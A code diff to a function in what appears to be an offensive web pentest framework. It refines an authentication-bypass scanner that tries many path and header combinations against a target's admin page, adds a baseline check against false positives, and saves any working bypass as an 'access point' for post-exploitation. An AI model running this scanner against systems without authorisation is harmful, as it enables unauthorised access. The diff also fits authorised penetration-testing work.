@@ -59,9 +59,19 @@ def run_web_auth_bypass(target, config):
         f"Testing {len(_BYPASS_HEADERS) * len(_BYPASS_PATHS)} combinations total."
     )
     base = config.http_path or "/admin"
+    # Baseline without bypass headers — only test bypass if baseline is restricted
+    base_resp = _req(target.host, target.port, config.http_use_tls, base,
+                     follow_redirects=False)
+    base_status = base_resp["status"] if base_resp else 0
+    base_size   = base_resp["size"] if base_resp else 0
+    if base_status == 200 and b"login" not in (base_resp["body"] or b"").lower():
+        console.print(f"  [dim]Baseline {base} already returned 200 ({base_size}b) — skipping bypass false-positives[/dim]")
+        return
+
     total = len(_BYPASS_PATHS) * len(_BYPASS_HEADERS)
     tested = 0
     found_any = False
+    first_bypass: tuple[str, dict] | None = None
     for path in _BYPASS_PATHS:
         for hdrs in _BYPASS_HEADERS:
             tested += 1
@@ -70,10 +80,15 @@ def run_web_auth_bypass(target, config):
                 f"  [dim]  [{tested:>4}/{total}] {path} + {list(hdrs.keys())[0]}[/dim]",
                 end="\r"
             )
-            resp = _req(target.host, target.port, config.http_use_tls, path, headers=h)
+            resp = _req(target.host, target.port, config.http_use_tls, path,
+                        headers=h, follow_redirects=False)
             if not resp:
                 continue
-            if resp["status"] == 200 and b"login" not in resp["body"].lower():
+            if (
+                resp["status"] == 200
+                and b"login" not in resp["body"].lower()
+                and abs(resp["size"] - base_size) > 32
+            ):
                 console.print()
                 _found(f"AUTH BYPASS!", f"{path} + headers={list(hdrs.keys())}")
                 save_text(
@@ -82,11 +97,35 @@ def run_web_auth_bypass(target, config):
                     f"bypass_{path.replace('/','_')}.txt",
                     host=target.host, subdir="web",
                 )
+                if not first_bypass:
+                    first_bypass = (path, dict(hdrs))
+                    try:
+                        from modules.attacks.post_exploit import save_access_point
+                        save_access_point(
+                            target,
+                            method="auth_bypass",
+                            evidence={"bypass_path": path, "bypass_headers": dict(hdrs)},
+                        )
+                    except Exception:
+                        pass
                 found_any = True
     console.print()
     if not found_any:
         _fail("No auth bypass found",
               f"tested {total} path/header combinations")
+        return None
+
+    from modules.finding import FindingResult, VerificationStatus, Severity
+    f = FindingResult(
+        vuln_name="Auth Bypass",
+        endpoint=f"http{'s' if config.http_use_tls else ''}://{target.host}:{target.port}{first_bypass[0]}",
+        technique="header_path_bypass",
+        severity=Severity.HIGH,
+        verification_status=VerificationStatus.VERIFIED,
+    )
+    f.set_confidence(0.90)
+    f.extras = {"bypass_path": first_bypass[0], "bypass_headers": first_bypass[1]}
+    return f
 
 
 # ---------- 12. web_jwt_attack ----------
